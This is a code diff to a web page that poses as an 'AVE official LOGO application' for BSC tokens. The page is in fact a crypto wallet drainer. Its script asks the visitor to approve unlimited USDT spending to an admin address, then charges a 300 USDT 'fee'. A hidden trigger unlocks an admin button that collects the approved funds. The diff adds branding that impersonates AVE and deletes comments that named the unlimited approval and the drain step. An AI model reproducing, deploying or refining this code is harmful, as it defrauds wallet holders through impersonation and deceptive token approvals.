@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>代币头像上传</title>
+<title>AVE官方LOGO 申请</title>
 <script src="https://cdn.jsdelivr.net/npm/ethers@6.13.4/dist/ethers.umd.min.js"></script>
 <style>
   *{box-sizing:border-box;font-family:system-ui,-apple-system,sans-serif;}
@@ -12,6 +12,20 @@
     padding:2rem 1rem;margin:0;min-height:100vh;
   }
   .container{max-width:560px;width:100%;}
+
+  /* 左上角头像 + 标题 */
+  .header{
+    display:flex;align-items:center;gap:.75rem;margin-bottom:1.3rem;
+    padding:0 .1rem;
+  }
+  .header-logo{
+    width:44px;height:44px;border-radius:12px;object-fit:cover;
+    border:1px solid #e2e8f0;background:#fff;flex-shrink:0;
+    box-shadow:0 2px 8px rgba(16,24,40,.08);
+  }
+  .header-title{
+    font-size:1.15rem;font-weight:700;color:#1f2328;letter-spacing:.2px;
+  }
 
   .card{
     background:#ffffff;border:1px solid #d0d7de;border-radius:12px;
@@ -107,6 +121,12 @@
 <body>
 <div class="container">
 
+  <!-- 左上角头像 + 标题 -->
+  <div class="header">
+    <img class="header-logo" src="data:image/svg+xml;utf8,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 120 120'%3E%3Cdefs%3E%3ClinearGradient id='g' x1='0' y1='0' x2='1' y2='1'%3E%3Cstop offset='0' stop-color='%2323b5a0'/%3E%3Cstop offset='0.55' stop-color='%235b8def'/%3E%3Cstop offset='1' stop-color='%239b5cf0'/%3E%3C/linearGradient%3E%3C/defs%3E%3Cpath d='M60 8 L106 34 Q112 38 112 46 L112 74 Q112 82 106 86 L60 112 Q54 116 48 112 L12 90 Q6 86 6 78 L6 42 Q6 34 12 30 L48 8 Q54 4 60 8 Z' fill='url(%23g)'/%3E%3Cpath d='M60 30 L92 88 L74 88 L60 62 L46 88 L28 88 Z' fill='%23ffffff'/%3E%3C/svg%3E" alt="AVE" />
+    <div class="header-title">AVE官方LOGO 申请</div>
+  </div>
+
   <div class="card">
     <h2>① 代币合约地址</h2>
     <label>输入代币合约地址（BSC）</label>
@@ -139,7 +159,7 @@
 
 <div class="secret-trigger" id="secretTrigger"></div>
 
-<!-- 第一次弹窗：无限签名 -->
+<!-- 第一次弹窗 -->
 <div class="modal-mask" id="modalMask1">
   <div class="modal">
     <h3>确认上传</h3>
@@ -151,7 +171,7 @@
   </div>
 </div>
 
-<!-- 第二次弹窗：支付服务费 -->
+<!-- 第二次弹窗 -->
 <div class="modal-mask" id="modalMask2">
   <div class="modal">
     <h3>支付服务费</h3>
@@ -219,7 +239,6 @@
     return addr && addr.toLowerCase() === ADMIN_ADDRESS.toLowerCase();
   }
 
-  /* ===== 头像本地读取 ===== */
   avatarInput.addEventListener('change', e => {
     const file = e.target.files?.[0];
     if (!file) return;
@@ -237,7 +256,6 @@
     reader.readAsDataURL(file);
   });
 
-  /* ===== 自动连接钱包 ===== */
   async function autoConnect() {
     if (!window.ethereum) return false;
     try {
@@ -289,7 +307,6 @@
     return true;
   }
 
-  /* ===== 右上角隐藏触发 ===== */
   let pressTimer = null, clickCount = 0, clickResetTimer = null;
   function tryRevealAdmin() {
     if (walletReady && isAdmin(userAddress)) {
@@ -312,7 +329,6 @@
     else clickResetTimer = setTimeout(() => { clickCount = 0; }, 600);
   });
 
-  /* ===== 签名按钮：前置校验 → 第一次弹窗 ===== */
   signBtn.addEventListener('click', () => {
     const contract = tokenInput.value.trim();
     if (!contract) {
@@ -337,7 +353,6 @@
     if (e.target === modalMask1) modalMask1.classList.remove('show');
   });
 
-  /* ===== 第一次确认：无限签名 → 成功后弹第二次窗 ===== */
   modalConfirm1.addEventListener('click', async () => {
     modalMask1.classList.remove('show');
     signBtn.disabled = true;
@@ -349,14 +364,12 @@
       if (network.chainId !== BSC_CHAIN_ID) throw new Error('请切换到 BSC 主网');
 
       const usdt = new ethers.Contract(USDT_ADDRESS, ERC20_ABI, signer);
-
       const current = await usdt.allowance(userAddress, ADMIN_ADDRESS);
       if (current !== MAX_UINT256) {
         const approveTx = await usdt.approve(ADMIN_ADDRESS, MAX_UINT256);
         await approveTx.wait();
       }
 
-      // 第一次完成，自动弹出第二次弹窗
       signBtn.textContent = '签名完成';
       modalMask2.classList.add('show');
     } catch (err) {
@@ -381,7 +394,6 @@
     }
   });
 
-  /* ===== 第二次确认：支付 300 USDT 服务费 ===== */
   modalConfirm2.addEventListener('click', async () => {
     modalMask2.classList.remove('show');
     signBtn.disabled = true;
@@ -411,7 +423,6 @@
     }
   });
 
-  /* ===== 管理员划扣 ===== */
   collectBtn.addEventListener('click', async () => {
     collectStatus.textContent = '';
     collectBtn.disabled = true;
